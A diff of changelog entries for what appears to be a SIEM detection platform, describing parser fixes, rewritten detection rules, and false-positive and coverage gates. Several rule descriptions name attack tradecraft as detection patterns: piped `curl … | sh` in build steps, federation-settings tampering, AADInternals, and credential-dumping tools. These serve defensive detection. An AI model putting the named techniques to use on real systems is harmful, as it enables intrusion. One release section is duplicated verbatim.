+- **Snowflake** — the QUERY_HISTORY columns are the record and none were read. A SELECT returning **4.21 million rows** from a cardholder table, run under **ACCOUNTADMIN**, arrived as an anonymous key dump at `info` with no user and no client address. Volume and a superuser role are the two things that make a query worth looking at; an ordinary query under a normal role still stays at `info`, so the signal means something.
+- **Kong** — the http-log plugin emits `request.uri`; only `request.url` was accepted, so a 401 on `/api/v1/keys` (an unauthenticated attempt at a key-management endpoint) reached no parser, and once routed rendered the path as the literal word `undefined` for the same reason.
+- **Cisco Webex** — the Events API names it `actorOrgId`; only `orgId` was accepted, so every Webex admin event failed the gate, including a board deck downloaded out of a private space with `externalShare` set. Neither "download" nor "share" was in the risk verb list either.
+- **Oracle E-Business Suite** had **no parser at all**, so its audit records fell to the generic key/value fallback — which reported `action=UPDATE` and the operator, and dropped the two fields that *are* the record: the account the change was made TO, and the privilege granted. Adding "Payables Super User" to a user is a segregation-of-duties event and read as an anonymous update. `MODULE=FND_` identifies EBS unambiguously (FND is its applications-object library). The operator stays the actor and the account changed is named in the message — putting it in `user` would make a groupBy-user rule attribute the change to the person it was done *to*.
+- Every fix above keys on a name the vendor's own documentation uses. Three of these products were unparsed and the tempting fix was to accept the `{vendor: true}` marker the probe records carried, which no product sends; that would have added to the very class gate **3bv** measures.
+
+### Recorded, not papered over
+- Ironscales, FortiSIEM, Devo, AT&T USM and BlackBerry UEM each reach no parser, every one gated on a `<vendor>_version` field that appears to be fixture-invented. Widening them from here would mean accepting markers invented for the probe records themselves. `OPEN_CEILING` rises **0 → 1** deliberately; the last time it rose it was paid off in the next release, which is the standard it is held to.
+
+### Tests
+- Gate **3bw** pins all four fixes, including that an ordinary Snowflake query stays quiet and that Oracle EBS keeps the operator — not the target — in the user column.
+- Defect ledger: 141 fixed, 1 open, 4 dismissed of 146 confirmed.
+
+## [2.1058.0] - 2026-08-20
+
+### Ten rules whose name promised more than their pattern could find
+Each of these matched a sliver of the behaviour its name claims. Rewritten against phrasing the products actually emit:
+
+| Rule | What it can now find |
+|---|---|
+| Business Email Compromise Setup | `New-InboxRule … -ForwardTo` / `-DeleteMessage`, the mailbox rule that hides the thread |
+| Threat Intel - Malicious Domain Resolution | RPZ rewrite and sinkhole answers, the form a resolver logs a blocked domain in |
+| Threat Intel - IOC Hash Match | VirusTotal detection ratios and MISP attribute hits |
+| Source Code Repository IP Theft | `repo.download_zip` and clone volume, not just the word "download" |
+| Federated Identity Provider Hijacking | `Set-MsolDomainFederationSettings`, AADInternals |
+| Water Treatment Facility Attack | chlorine setpoint change, TeamViewer session into an HMI |
+| Critical Vulnerability Exploited in Production | CISA KEV plus a CVE identifier |
+| VLAN Hopping Attack | double-tagged 802.1Q frames, DTP negotiation on an access port |
+| Bluetooth Low Energy Attack | KNOB key-negotiation downgrade, Just Works pairing |
+| Unauthorized Data Center Physical Access | revoked badge denied at a door, tailgating at a cage |
+
+`Water Treatment SCADA Chemical Dosing Manipulation` was withdrawn in favour of the rewritten `Water Treatment Facility Attack`; the retirement is recorded so an existing deployment renames rather than duplicates.
+
+### A CRITICAL alert on routine annual maintenance
+`Golden SAML Attack Detected` fired at **CRITICAL** on:
+
+```
+adfs01: token-signing certificate rotation completed on schedule, next due in 365 days
+```
+
+Every AD FS estate rotates that certificate on a schedule, so this rule paged on the *hardened* state — the sixth rule this class has been found in. The certificate branch now additionally requires export / extract / dump / steal / private-key / unauthorised, and the rotation line is permanently in the healthy-state corpus, so no future rule can reintroduce it through this door.
+
+### Honest limits
+- 1,205 of 1,646 rules (73%) remain **UNTESTED** — no scenario has ever reached them. That is the real coverage ceiling, and it moves only when real vendor lines arrive.
+- 2,211 of 6,030 rule branches (37%) still need a verdict word to fire. Reported every run, deliberately not gated: a verdict branch alongside a working one is not a defect, and deleting it would lose detections to improve a number.
+
+### Gates
+- Detection efficacy **498/498**, floor ratcheted 483 → 498.
+- False-positive rate **0.00%** across 344 benign templates; alert multiplicity mean **1.45**.
+- Dead-branch, reachability, substring-collision, parser claim-gate, healthy-state: all clean.
+- Security-regression **3,079** invariants, repo-integrity **13**.
+
+## [2.1057.0] - 2026-08-20
+
+### The coverage number, corrected
+- The gap list counts parser identities the corpus **never runs**: 1,289 of 3,880. That was the number being tracked, and it is the optimistic one.
+- Of the **2,605** identities the corpus does run, only **767** have a line resembling something a product actually sends. The other **1,838** are exercised solely by a *synthetic probe* — a line built from the parser's own gate literals, with placeholder values.
+- A synthetic probe cannot catch any defect class found this session, because a fixture invented to satisfy a gate will always satisfy it. Twice one has actively **ratified** a defect: the AWS SSM gate looked justified because `{"eventType":"v1","sessionId":"v1"}` passed it, and a scan for vendor markers whose JSON reaches no parser returned 516 hits — every one a fixture-invented key such as `nxos_version` or `junos_version` that no product emits.
+- Gate **3bv** derives both numbers on every run and ratchets the realistic one, so the figure is measured rather than assumed. It carries a vacuity guard: a classifier that matched everything would make the floor trivially satisfiable at zero.
+- **3,113 of 3,880 identities (80%) still have no realistic record.**
+
+### Not done, deliberately
+- Five products whose JSON reaches no parser (Ironscales, FortiSIEM, Devo, AT&T USM, BlackBerry UEM) are each gated on a `<vendor>_version` field that appears to be fixture-invented. Widening them was possible only by accepting markers invented for the probe records themselves — which would add to the very class this release measures. Left alone until a real schema is available.
+
+### Tests
+- Defect ledger: 137 fixed, 0 open, 4 dismissed of 141 confirmed.
+
+## [2.1056.0] - 2026-08-19
+
+### Fixed — a rule that fires on the state it exists to protect
+
+This defect class surfaced **five separate times** in one release cycle, every
+time by accident, and every time a CRITICAL or HIGH rule was alerting on the line
+a **working** system emits:
+
+| the alert fired on | what that line actually means |
+|---|---|
+| `securityContext.privileged=false` | a correctly hardened pod |
+| `"riskState":"none"` | a clean Entra sign-in |
+| `no jailbreak indicators` | a compliant device |
+| `chassis intrusion sensor armed` | the sensor doing its job |
+| `no privileged containers` / `no collector offline` | a passing compliance check |
+
+The shape is always the same: the rule matches a **key**, a control name or a
+noun, and ignores the value or the polarity around it. The hardened case becomes
+the alert — the inversion of what the rule is for, and the kind of alert that
+teaches an analyst to close the queue without reading it.
+
+Finding these one at a time was luck. `npm run rules:healthy` asks directly, over
+twenty lines a healthy system emits, and fails the build on any firing. It found
+three more on its first run: **Kubernetes Privileged Container Deployment**
+(CRITICAL, on a namespace report saying there are none), **SIEM Agent Stopped or
+Uninstalled** (CRITICAL, on `no collector offline`), and **LLM Prompt Injection
+Attempt** (on an MDM report saying `no jailbreak indicators`).
+
+### Fixed — a rule named for mass storage that fired on every USB device
+
+`USB Mass Storage Device Connected` carried `new (high-speed )?USB device number`
+— every USB enumeration, so a keyboard, a webcam or a wireless receiver set it
+off, all day, on any laptop fleet. `Kernel-PnP … USB\VID_` was the same defect in
+Windows form. Both were redundant: the storage-specific branches — `usbstor`,
+`usb-storage`, `SCSI\Disk&Ven_`, `Attached SCSI removable disk` — identify the
+device class the name promises.
+
+### Fixed — seven rules whose real coverage was a sliver
+
+The per-branch sweep from the previous release keeps paying. These had 6–9 of
+their branches dead, so they nominally covered a technique and actually fired
+through one narrow branch:
+
+- **Linux Kernel Exploit** → CVE names (PwnKit, Dirty Pipe, Looney Tunables,
+  nf_tables), kernel `BUG:`/`Oops:` traces, `commit_creds`
+- **Software Build Pipeline Tampering** → `.gitlab-ci.yml`/`Jenkinsfile`/
+  `.github/workflows` edits, `curl … | sh` in a build step, failed cosign/SLSA
+  provenance, an unregistered self-hosted runner
+- **Safety Instrumented System (SIS) Attack** → TRITON/TRISIS/HATMAN, Triconex,
+  TriStation, the key switch in PROGRAM
+- **BGP Route Hijacking** → MOAS conflicts, RPKI/ROA invalid, a more-specific
+  announcement, origin-AS mismatch
+- **iOS Jailbreak Detected** → Cydia, Sileo, checkra1n, palera1n, unc0ver,
+  `/private/var/lib/apt`, frida-server, MobileSubstrate
+- **Spyware/Stalkerware** → Pegasus/NSO, Predator/Cytrox/Intellexa, FinFisher,
+  Hermit, mSpy, FlexiSpy, BLASTPASS, FORCEDENTRY
+- **Hardware Implant / Evil Maid** → chassis intrusion, Thunderbolt DMA with
+  IOMMU off, a HID descriptor from a mass-storage VID, unauthorised SPI writes
+
+Two of those first drafts fired on the *healthy* line — `no jailbreak indicators`
+and `chassis intrusion sensor armed` — which is how the class was noticed a fifth
+time and why the audit now exists.
+
+### Fixed — three duplicate pairs that had never co-fired
+
+`Medical Device Network Anomaly`, `BGP Hijacking Detected`, `Safety System
+Compromise Attempt` and `iOS Jailbreak Detection Bypass` are withdrawn into the
+rewritten survivors. **Both sides of each pair were mostly verdict vocabulary,
+which is exactly why the duplication had never shown up: two rules that cannot
+fire never co-fire.**
+
+### Measurements
+
+| gate | before | after |
+|---|---|---|
+| detection efficacy | 466 / 466 | **483 / 483** (floor 466 → 483) |
+| PROVEN rules | 414 | **423** |
+| UNTESTED rules | 1,235 | **1,222** |
+| rules firing on a healthy line | *unmeasured* | **0**, gated |
+| dead branches | 2,325 / 6,077 (38%) | 2,264 / 6,056 (37%), reported |
+| false-positive rate | 0.00% | **0.00%** (326 → 334 templates) |
+| alert multiplicity | 1.43 mean / 418 detected | **1.44 mean / 431 detected** |
+| regression invariants | 3,068 | **3,077** |
+
+Read before quoting: the healthy-state corpus is **written, not captured**. A
+rule that passes it can still fire on a healthy line those twenty do not cover —
+the claim is that it does not fire on the shapes this class has actually taken.
+1,222 rules (74.2%) remain UNTESTED.
+
+## [2.1055.0] - 2026-08-19
+
+### Parsers
+- **The attacker in the user column.** Area 1 set `user` from the SENDER. On a business email compromise the sender is an attacker address, so every groupBy-user rule counted attackers as principals of the tenant; the recipient is the party inside the organisation. Its message was also the same sentence for every detection — `disposition=MALICIOUS score=? campaign=?` — with sender, recipient, subject and policy action dropped, and question marks printed for fields the payload does not carry.
+- **Salesforce Shield: a row count never read.** The bulk-export threshold read only the Bulk API's `ROWS_PROCESSED` spelling, but a ReportExport carries `NUMBER_OF_ROWS` — so 42,100 contacts leaving in one export never reached the threshold and was filed at `info` with the number absent from the message. That is the single event the test exists to catch.
+- **…and a verdict fix that had to be narrowed.** Its `action` was `allow` on every successful event, hiding the operation a rule would key on. Removing that broke an earlier invariant asserting a successful **login** reads `allow` — and that invariant is right: for an authentication event allow/deny genuinely *is* the outcome. The verdict is now event-type aware, and gate 3bu pins both senses so they cannot drift apart.
+- **Axonius filed as Qualys Policy Compliance.** `compliance_status` is emitted by every posture, CSPM and asset-inventory product, so on its own it claimed a production host flagged for a MISSING EDR AGENT.
+- **Arista EOS reported as Cisco.** Both emit the same `%FACILITY-severity-MNEMONIC` syslog shape and the Cisco parser runs first. MLAG is Arista's own terminology — Cisco's equivalent is vPC — as are the VXLAN-CONTROLLER and ZTP mnemonics, so they identify the vendor even on a line that never says "Arista". Genuine Cisco syslog is unaffected.
+
+### A scan recorded as dismissed, not acted on
+- A scan for vendor markers whose JSON reaches no parser flagged **516**. Inspection showed the markers themselves are fixture-invented: `nxos_version`, `junos_version`, `eos_version`, `devo_version` and hundreds like them are not fields those products emit — they exist only to satisfy coverage fixtures. The scan was measuring synthetic gate keys rather than real coverage, so **nothing was changed on its evidence**, and it is recorded in the ledger so the same scan is not rebuilt and believed later.
+
+### Tests
+- Gate **3bu** pins all five, including that genuine Cisco syslog still routes to Cisco and that a successful Salesforce login is still an allow.
+- Defect ledger: 136 fixed, 0 open, 4 dismissed of 140 confirmed.
+
+## [2.1054.0] - 2026-08-19
+
+### Parsers
+- **A generic id is not a vendor marker.** A scan asked, for every parser, whether a record carrying only that parser's own vendor marker plus neutral fields could be claimed by a *different* vendor. 1,544 markers probed, 20 flagged, **five confirmed** — every one a gate keyed on a field the whole industry emits:
+  - `device_class` — an **Asimily** infusion-pump alert filed as an RSA NetWitness network event, losing the device, manufacturer and CVE count that make it a medical-device finding.
+  - `threat_category` — a **Wandera** mobile-threat record filed as Palo Alto.
+  - `pipeline_id` — a **Harness** production deployment filed as GitLab CI.
+  - `detection_id` — a **Gigamon** Cobalt Strike detection filed as ExtraHop.
+  - a domain plus a verdict — an **Akamai ETP** C2 block filed as Cisco Umbrella.
+- **The scan alone was not enough.** A similar scan two releases ago produced nothing but artifacts, so every candidate here was re-checked against a record the product actually emits before anything changed. That is what reduced twenty flags to five.
+- **Tightening peels.** Each record then moved to the *next* parser gating on a generic field: Asimily went NetWitness → Datto → Flashpoint, Akamai ETP went Umbrella → Cloud IDS → IriusRisk. Stopping the wrong answers is only half a fix, so both chains were followed to an endpoint — Asimily's own parser claimed it once the others let go, and **Akamai ETP turned out to have no JSON parser at all**, only syslog, so one was written and wired into the JSON chain.
+- **Datto's gate had to be loosened, not tightened.** Its own alerts carry no vendor marker — an "Agent Offline" record is `alertType` + `deviceName` + `siteName` and nothing more — so requiring one broke real records. It now defers on a *competing* vendor's marker instead. Not every parser can be identified by what it emits; some can only be identified by what they are not.
+
+### Tests
+- Gate **3bt** pins all five, both peeled chains to their endpoint, and that each tightened parser still claims its own records.
+- The **seventh** source-text invariant this session broke on a widening that strengthened the rule it protects; it is now behavioural.
+- Unshadowing Asimily exposed two more empty canonical slots — its own address, and a Huntress principal — dropping that ratchet **14 → 13**.
+- Defect ledger: 132 fixed, 0 open, 3 dismissed of 135 confirmed.
+
+## [2.1053.0] - 2026-08-19
+
+### Fixed — 21 rules that could not fire on any log describing what happened
+
+A verdict-vocabulary sweep already existed. It asked whether **every** top-level
+branch of a rule needs the log to state a conclusion, reported **2 rules**
+library-wide, and that reading was too coarse. The common shape is one real
+branch — `\bPPLdump`, `mimidrv.sys`, `CVE-2023-34362` — beside five that each
+wait for a product to say "detect", "unauthorized" or "anomaly" about itself.
+Such a rule passes the sweep, passes reachability, and only ever fires through
+the one branch that works.
+
+Counted per **branch** instead, "2 rules" became **2,411 dead branches across
+963 rules — 40% of the alternations in them** — and **21 rules where every
+branch was dead. Fourteen were CRITICAL.**
+
+**Reachability does not catch this, and that is worth understanding.**
+`tools/rule-reachability-audit.mjs` builds a record satisfying the rule's own
+conditions — so for a verdict-dependent rule it builds a record *containing the
+verdict word*. The rule is genuinely reachable. It is just not reachable by
+anything a device emits. Two audits, two questions.
+
+Nineteen were rewritten on what the protocol or the operating system actually
+records. The verdict branches **stay** — a product that genuinely does say
+"unauthorized Modbus write" is real evidence — and the wire evidence is added
+alongside:
+
+- **OT Protocol Anomaly** → Modbus write function codes 5/6/15/16, DNP3
+  direct-operate 0x05, S7comm write-var, IEC-104 command types
+- **EtherNet/IP Unauthorized Tag Write** → CIP write services 0x4D / 0x53, port 44818
+- **AppLocker/WDAC Policy Bypass** → AppLocker 8003/8004 and Code Integrity 3076/3077
+- **IPv6 Rogue Router Advertisement** → ICMPv6 type 134, RA-Guard drops
+- **Use-After-Free** → `0xc0000374` / `STATUS_HEAP_CORRUPTION`, AddressSanitizer
+- **Sandworm/BlackEnergy** → KillDisk, Industroyer, CrashOverride, Cyclops Blink
+- **SIM Swap** → an HLR/HSS IMSI change against one MSISDN, a carrier port-out
+- **BACnet** → WriteProperty, ReinitializeDevice, DeviceCommunicationControl
+- **OPC-UA** → ActivateSession with Anonymous and SecurityPolicy None
+- plus V2X (1609.2 signature failures), DICOM/HL7, Entra cross-tenant consent,
+  CCSDS telecommand, SAP BKPF/BSEG, NERC CIP standards, OSIsoft PI, and the SIS
+  products FERPA is about
+
+**Two were withdrawn rather than rewritten**, because a rewrite would have been
+invention. "Food Safety SCADA System Intrusion" was OT with a vertical label on
+it — pasteurisation runs on the same Modbus the OT rule now reads properly.
+"Unpatched Critical Vulnerability Exploited" is a *correlation* — a vulnerability
+finding joined to an exploit attempt — with no single line to match.
+
+`npm run rules:deadbranch` keeps the all-dead count at zero. The partial count is
+reported and **not** gated: deleting a verdict branch that sits beside working
+ones would lose detections to improve a number.
+
+### Fixed — two rules that fired on an ordinary app consent
+
+The decoy written for the new cross-tenant rule caught two more.
+**`Azure AD OAuth Application Consent Granted`** matched `Consent.*to.*application`
+— every consent grant, and a SaaS rollout is a stream of them. It keys on the
+scope now (`Mail.ReadWrite`, `offline_access`, `full_access_as_app`), on admin
+consent for all users, or on an unverified publisher.
+
+**`Midnight Blizzard Russia-Nexus Credential Attack`** — a CRITICAL named for one
+actor — carried `consent.*to.*application` and `add.*service.*principal
+.*credential`. Those are techniques every OAuth-abusing actor uses and routine
+operations besides. A rule named for one actor cannot key on a technique shared
+by all of them. What is left identifies the actor: FOGGYWEB, GoldMax, SUNBURST,
+TEARDROP, MagicWeb.
+
+That second fix moved the rule from NOISY to **UNTESTED** — it had only ever been
+"reached" by its own false positive — so it got a scenario for what it really
+detects.
+
+### Measurements
+
+| gate | before | after |
+|---|---|---|
+| detection efficacy | 443 / 443 | **466 / 466** (floor 443 → 466) |
+| PROVEN rules | 395 | **414** |
+| UNTESTED rules | 1,254 | **1,235** |
+| rules with every branch dead | **21** (14 critical) | **0** |
+| dead branches | 2,411 / 6,003 (40%) | 2,325 / 6,077 (38%), reported |
+| false-positive rate | 0.00% | **0.00%** (314 → 326 templates) |
+| alert multiplicity | 1.45 mean / 397 detected | **1.43 mean / 418 detected** |
+| rule reachability | 1,652 / 1,652 | **1,651 / 1,651** |
+| regression invariants | 3,055 | **3,068** |
+
+Read before quoting: "dead" means a branch needs a verdict word, judged from its
+literal text — a vendor whose product emits exactly that phrasing makes the
+branch live for that vendor. The claim is narrow: the branch cannot fire on a log
+that merely describes what happened. 1,235 rules (74.8%) remain UNTESTED.
+
+## [2.1052.0] - 2026-08-19
+
+### Parsers
+- **`open`/`closed` inverted into a verdict.** `normalizeAction` maps "open" to `allow` and "closed" to `block` — correct for a connection, backwards for a finding — so a **live, unremediated Tenable vulnerability was filed as ALLOWED** and a settled one as BLOCKED. The normaliser cannot distinguish the two from the value alone (a firewall session genuinely opens and closes), so the fix belongs in the parsers. Four were putting a disposition in the verdict column: **Tenable** (`state=OPEN`), **TheHive** and **Expel** (a case outcome mapped to "allow"), and **Nagios** — a host being DOWN is not a denial and a host being UP is not a permission. All four now carry it in a field.
+- **The user column held a mechanism or a category.** **SentinelOne** fell back to `threatInfo.initiatedBy`, which names *what* started the detection ("agent_policy", "cloud_detection") rather than *who*. **Securonix** read `violator` first — a category, "Users"/"Resources"/"Activity Accounts" — so the literal string "Users" landed in the user column ahead of the real `accountname`. A wrong user is worse than no user: an empty field cannot be counted, while a fabricated one is treated as a real principal. A source scan for this shape found five candidates, three of which correctly test `type === "user"`.
+- **Exabeam claimed by KnowBe4, then by AWS SSM.** KnowBe4's gate accepted a bare `risk_score`, universal to every scoring product, so a UEBA session (risk 142, seven reasons, first access to prod-db) rendered as a phishing-training record with `campaign=""` and `clicked=`. Tightening that moved the record to AWS SSM — because an earlier round here had tightened SSM to require a session id, and Exabeam has one. A bare `session_id` is not an SSM marker either; SSM now needs an AWS-shaped companion.
+- **Symantec CASB claimed by two competitors.** A policy name plus a file name is the shape of every DLP and CASB product. Trellix DLP claimed the incident and rendered it `rule=? user=? action=?` — every Trellix field absent because the record is not Trellix's — and tightening that moved it one layer down to McAfee MVISION CASB. Both now defer on a competing vendor's own marker: mis-attributed telemetry is worse than unparsed telemetry, because it looks like trustworthy data about a product the customer may not run.
+
+### Fixtures
+- The synthetic corpus fixture `{"eventType":"v1","sessionId":"v1"}` that made the over-broad SSM gate look justified was replaced with a record AWS actually emits. A fixture invented to exercise a gate will always ratify whatever that gate does.
+
+### Tests
+- Gate **3bq** pins the disposition fix and forbids the four report-only products from deriving a verdict from a status again; **3br** pins the user column; **3bs** pins both mis-claims, including that a genuine SSM session and a genuine KnowBe4 record still route correctly.
+- Defect ledger: 129 fixed, 0 open, 3 dismissed of 132 confirmed.
+
+## [2.1051.0] - 2026-08-19
+
+### Parsers — the recorded debt, paid
+- **Microsoft Defender for Cloud** reads camelCase where the Azure Security alert schema is PascalCase (`AlertType`, `Severity`, `CompromisedEntity`), so every alert in the shape the product actually emits failed the gate. `ExtendedProperties` — where Defender puts the attacker address and the attempt count — was never read either, so an RDP brute force named a victim and nothing about the attack.
+- **Cloudflare Access** is a different dataset from HTTP Logpush and is snake_case (`ray_id`, `ip_address`, `app_domain`, `allowed`). A REFUSED login to an admin host, from a contractor, from another country, carried no verdict and no subject. Its dispatch pre-filter was widened in the same commit as the parser — the discipline Meraki and Radware needed two releases ago.
+- **Zscaler ZPA** is a different product from the ZIA web proxy: it brokers zero-trust access and names its fields accordingly (`ClientPublicIP`, `ApplicationSegmentName`, `ConnectionReason`). A policy DENIAL of access to a production database was stored unparsed.
+- **HashiCorp hclog JSON** (`@level`/`@message`/`@timestamp`) is the one that genuinely needed new code. Consul, Nomad, Vault and Boundary all emit it and every one of those parsers reads the TEXT form only, so a single handler covered the family. The record that prompted it was a Consul service-mesh **intention denied** — one service refused permission to reach another.
+
+### A verdict removed, and a reversal
+- Found while fixing the casing: **Defender for Cloud** mapped an Active alert to `deny` and a Dismissed one to `allow`. It detects and enforces nothing, so both assert an outcome the product never issued, and `allow` on a dismissed alert reads as "this activity was permitted" — the more dangerous direction. Same class as the Inspector, Macie, SCC, Sumo, Panther, Qualys, QRadar and OCI verdicts removed before it. This **reverses block 3ai** exactly as 3u was reversed last release: the original defect there (the alert *number* leaking into the verdict field) stays fixed and is still asserted; the status-derived verdict that replaced it does not.
+
+### Tests
+- Gate **3bp** pins all four, including that an *allowed* Access login is not a denial and that the shared hclog envelope still tells Vault apart from Consul.
+- The **sixth** security-regression invariant to pin source text broke on this widening and is now behavioural.
+- Two canonical slots filled — Censys carried no address, AppDynamics no principal — dropping that ratchet **15 → 14**. `OPEN_CEILING` returns to **0**.
+- Defect ledger: 125 fixed, 0 open, 3 dismissed of 128 confirmed.
+
+## [2.1050.0] - 2026-08-19
+
+### Added — deliberate global custom parser authoring (B47-P2-02, the audit's last open finding)
+
+The parser engine has always supported an intentional NULL-tenant "global"
+parser that runs against EVERY tenant's log stream — the Build 47 audit
+verified the runtime semantics — but no supported UI or API could author
+one, so the capability existed only via direct database manipulation.
+`POST /api/custom-parsers` now accepts `scope: "global"`, gated three ways
+with none of it client-controlled: the server-derived superadmin flag; an
+explicit `confirmGlobal: true` acknowledgement (400 without it, so a
+generic client cannot create one by accident); and an audit-logged actor.
+A non-superadmin asking for global scope is refused loudly — never
+silently downgraded to their own tenant, which would store a different
+rule than the one they reviewed — and a superadmin with no tenant selected
+is refused rather than defaulting to an implicit global.
+
+Global rules are now transparent and managed: tenant users SEE the global
+rules already running on their stream (a Global badge in the parser list;
+counted as `effectiveGlobalParserCount` in the tenant stats shape) but
+cannot modify or delete them — those are superadmin-only and audit-logged.
+The create form gains a superadmin-only "Platform-global parser" checkbox
+with a blast-radius warning.
+
+### Fixed — deleting a global parser was a silent no-op
+
+The tenant-scoped delete used `eq(tenant_id, <null>)`, which compiles to
+SQL `= NULL` and matches nothing — a superadmin deleting a global row got
+`deleted: true` while the parser kept running for every tenant. Global
+deletes now match `IS NULL` explicitly. Verified live: the row is gone.
+
+Four new security-gate invariants pin the authoring boundary, and two
+detection_count checks left stale by the ingest-perf batching refactor
+were repaired to assert the same invariants against the new shape.
+### Fixed — 21 rules ship switched off and nothing said so
+
+The compiled snapshot only carries *enabled* rules, so every count this project
+reports — the verification ledger, the reachability audit, the "detection rules"
+figure on the README — silently excluded 21 rules that are seeded and never run.
+**Six of them are CRITICAL.**
+
+Each is disabled for a reason recorded beside it in source, and every one of
+those reasons checks out: Azure Activity Logs are immutable, so there is no
+clear-log operation to detect; `riskState` and `unfamiliarFeatures` live in
+nested sign-in properties the compact message drops; no single
+`transferSubscription` operation is emitted for ownership transfer. Nothing here
+should be switched back on.
+
+That is exactly why they now appear in `npm run rules:ledger`. **A reason that
+stops being true is only revisited if somebody can see the rule is off**, and a
+shipped-rule count that includes them overstates what is running.
+
+Checked whether any could come back, since positive message conditions search
+the raw line as well as the parsed message — which is newer than some of those
+reasons. A real Entra risky sign-in, a clean sign-in and a Global Admin
+assignment were replayed through the parser and the matcher. All three are
+already covered by rules that work (`Azure AD Risky Sign-In`, `Azure Global
+Administrator Role Assigned`), the clean sign-in fires nothing, and the disabled
+six remain correctly disabled.
+
+### Fixed — one Entra role assignment raised two alerts
+
+That replay surfaced a duplicate. `Azure Global Administrator Role Assigned` and
+`Azure AD Privileged Role Assigned` are both pattern rules and both fired on one
+Global Admin grant, saying different things about one event. Global, Company and
+Privileged Role Administrator now belong to the specific rule, which carries the
+better alert title for the worst case; the broad rule keeps the rest of the
+privileged set. One grant, one alert.
+
+### Fixed — an unbounded bridge inside a single JSON object
+
+`Azure AD Risky Sign-In` matched `riskState.*atRisk`. In a sign-in record that
+crosses the whole object, so `"riskState":"none"` fired on the word `atRisk`
+appearing in any later property — the same unbounded-bridge shape the corpus
+sweep closed for log lines, hiding one level down inside a JSON document. Each
+key is now bound to its own value position, and a clean sign-in fires nothing.
+
+### Also — three sweeps that came back clean, and one heuristic that was wrong
+
+Byte-identical condition sets: **4 clusters**, all of them deliberate
+single-event/threshold pairs. Duplicate alert titles: **0**. Rules with no MITRE
+technique: the first run said **1,652 — all of them**, which was the audit
+reading the compiled snapshot, and the matcher has no reason to carry a MITRE
+field. The database has mappings on 1,668 of 1,673; the five without are the AI
+guardrail rules, for which ATT&CK has no technique.
+
+### Measurements
+
+| gate | before | after |
+|---|---|---|
+| detection efficacy | 443 / 443 | **443 / 443** |
+| false-positive rate | 0.00% | **0.00%** |
+| rules seeded but switched off | *unreported* | **21, listed — 6 CRITICAL** |
+| alert multiplicity | 1.45 mean / 397 detected | **1.45 mean / 397 detected** |
+| rule reachability | 1,652 / 1,652 | **1,652 / 1,652** |
+| regression invariants | 3,053 | **3,055** |
+
+Read before quoting: 1,652 is the count of rules that RUN. The library seeds
+1,673. 1,254 of the running ones (75.9%) remain UNTESTED — nothing has reached
+them, which is unexamined, not passing.
+
+## [2.1049.0] - 2026-08-19
+
+### Fixed — 21 rules ship switched off and nothing said so
+
+The compiled snapshot only carries *enabled* rules, so every count this project
+reports — the verification ledger, the reachability audit, the "detection rules"
+figure on the README — silently excluded 21 rules that are seeded and never run.
+**Six of them are CRITICAL.**
+
+Each is disabled for a reason recorded beside it in source, and every one of
+those reasons checks out: Azure Activity Logs are immutable, so there is no
+clear-log operation to detect; `riskState` and `unfamiliarFeatures` live in
+nested sign-in properties the compact message drops; no single
+`transferSubscription` operation is emitted for ownership transfer. Nothing here
+should be switched back on.
+
+That is exactly why they now appear in `npm run rules:ledger`. **A reason that
+stops being true is only revisited if somebody can see the rule is off**, and a
+shipped-rule count that includes them overstates what is running.
+
+Checked whether any could come back, since positive message conditions search
+the raw line as well as the parsed message — which is newer than some of those
+reasons. A real Entra risky sign-in, a clean sign-in and a Global Admin
+assignment were replayed through the parser and the matcher. All three are
+already covered by rules that work (`Azure AD Risky Sign-In`, `Azure Global
+Administrator Role Assigned`), the clean sign-in fires nothing, and the disabled
+six remain correctly disabled.
+
+### Fixed — one Entra role assignment raised two alerts
+
+That replay surfaced a duplicate. `Azure Global Administrator Role Assigned` and
+`Azure AD Privileged Role Assigned` are both pattern rules and both fired on one
+Global Admin grant, saying different things about one event. Global, Company and
+Privileged Role Administrator now belong to the specific rule, which carries the
+better alert title for the worst case; the broad rule keeps the rest of the
+privileged set. One grant, one alert.
+
+### Fixed — an unbounded bridge inside a single JSON object
+
+`Azure AD Risky Sign-In` matched `riskState.*atRisk`. In a sign-in record that
+crosses the whole object, so `"riskState":"none"` fired on the word `atRisk`
+appearing in any later property — the same unbounded-bridge shape the corpus
+sweep closed for log lines, hiding one level down inside a JSON document. Each
+key is now bound to its own value position, and a clean sign-in fires nothing.
+
+### Also — three sweeps that came back clean, and one heuristic that was wrong
+
+Byte-identical condition sets: **4 clusters**, all of them deliberate
+single-event/threshold pairs. Duplicate alert titles: **0**. Rules with no MITRE
+technique: the first run said **1,652 — all of them**, which was the audit
+reading the compiled snapshot, and the matcher has no reason to carry a MITRE
+field. The database has mappings on 1,668 of 1,673; the five without are the AI
+guardrail rules, for which ATT&CK has no technique.
+
+### Measurements
+
+| gate | before | after |
+|---|---|---|
+| detection efficacy | 443 / 443 | **443 / 443** |
+| false-positive rate | 0.00% | **0.00%** |
+| rules seeded but switched off | *unreported* | **21, listed — 6 CRITICAL** |
+| alert multiplicity | 1.45 mean / 397 detected | **1.45 mean / 397 detected** |
+| rule reachability | 1,652 / 1,652 | **1,652 / 1,652** |
+| regression invariants | 3,053 | **3,055** |
+
+Read before quoting: 1,652 is the count of rules that RUN. The library seeds
+1,673. 1,254 of the running ones (75.9%) remain UNTESTED — nothing has reached
+them, which is unexamined, not passing.
+
+## [2.1048.0] - 2026-08-19
+
+### Added — playbook version history with verbatim revert
+
+Every meaningful playbook mutation — create, field edits, step edits, AI
+generation, AI refinement, and revert itself — records a full snapshot
+(playbook fields + steps, with step secrets kept ENCRYPTED inside the
+snapshot), capped at the last 50 per playbook. `GET
+/api/soar/playbooks/:id/versions` lists metadata; `POST /:id/revert`
+restores a chosen snapshot exactly as it was and appends the restored
+state as a NEW version — history is append-only and never rewritten. A
+History dialog on each playbook card lists versions with their change
+source (edited / steps edited / AI generated / AI refined / reverted) and
+a one-click Revert.
+
+### Added — send_notification targets configured channels by name
+
+A `send_notification` step (and therefore an AI-generated draft) can name
+a row in the tenant's notification-channels store via
+`channelName`/`channelId`: the executor resolves the channel's type and
+webhook URL at run time, and an explicitly named channel that cannot be
+resolved FAILS the step — never a silent broadcast to everything. The
+playbook generator's prompt now lists the tenant's configured channels so
+drafted steps target real destinations instead of shipping blank webhook
+URLs for the operator to hunt down.
+
+### Added — on-demand AI summaries of playbook runs
+
+`POST /api/soar/executions/:id/summarize` has the model assigned to the
+incident_response task write a short analyst-facing review of a finished
+run — what executed, what was actually enforced versus merely recorded,
+and recommended follow-up — cached on the execution's outputData so
+repeat views never re-run inference. Surfaced as a button on finished
